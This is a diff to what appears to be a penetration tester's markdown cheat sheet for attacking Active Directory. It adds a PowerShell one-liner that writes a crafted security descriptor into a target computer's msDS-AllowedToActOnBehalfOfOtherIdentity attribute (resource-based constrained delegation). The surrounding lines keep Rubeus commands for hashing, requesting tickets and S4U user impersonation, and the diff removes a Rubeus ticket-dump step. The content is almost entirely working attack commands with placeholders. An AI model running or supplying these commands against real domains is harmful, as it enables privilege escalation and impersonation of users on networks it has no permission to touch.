@@ -87,13 +87,22 @@ Rubeus.exe hash /password:<password> /user:<computername>$ /domain:<domain>
 Rubeus.exe asktgt /user:<computer>$ /aes256:<hash> /nowrap
 ```
 
+## Create a security descriptor with the SID. 
+
+```
+powershell $sd = New-Object Security.AccessControl.RawSecurityDescriptor "O:BAD:(A;;CCDCLCSWRPWPDTLOCRSDRCWDWO;;;<SID>)"; $sddb = New-Object byte[] ($sd.BinaryLength); $sd.GetBinaryForm($sddb, 0); Get-DomainComputer -Identity "<computername>" | Set-DomainObject -Set @{'msDS-AllowedToActOnBehalfOfOtherIdentity' = $sddb} -Verbose
+```
+
+* The SID needs to be the SID of the domain computer you created
+* The `Get-Domain-Computer -Identity` value is the server you have WriteProperty rights to. This is the server where the `msDS-AllowedToActOnBehalfOfOtherIdentity` attribute is being set on. 
+
+
+
 ## Perform S4U impersonation
 
 * Use the machine account on the computer you control to perform S4U impersonation with a TGT or hash (RC4/AES).
 
 ```
-Rubeus.exe triage
-Rubeus.exe dump /luid:<luid> /service:krbtgt /nowrap
 Rubeus.exe s4u /user:<machine account> /impersonateuser:<user to impersonate> /msdsspn:<SPN> /ticket:<TGT>
 ```
 
